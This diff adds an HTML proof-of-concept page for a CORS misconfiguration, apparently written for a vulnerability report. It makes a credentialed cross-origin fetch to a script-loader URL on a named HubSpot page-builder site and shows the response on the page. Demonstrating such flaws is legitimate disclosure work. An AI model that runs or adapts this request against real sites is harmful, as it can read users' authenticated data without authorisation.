@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html>
+  <body>
+    <h2>CORS Misconfiguration Proof of Concept</h2>
+    <pre id="output">Testing...</pre>
+
+    <script>
+      var url = "https://boots-and-saddle-riding-club-45561712.hubspotpagebuilder.com/hs/scriptloader/45561712.js";
+
+      fetch(url, {
+        method: 'GET',
+        credentials: 'include'
+      })
+      .then(response => response.text())
+      .then(data => {
+        document.getElementById("output").innerText =
+          "Data successfully retrieved from vulnerable domain:\n\n" + data;
+      })
+      .catch(error => {
+        document.getElementById("output").innerText = "Error: " + error;
+      });
+    </script>
+  </body>
+</html>
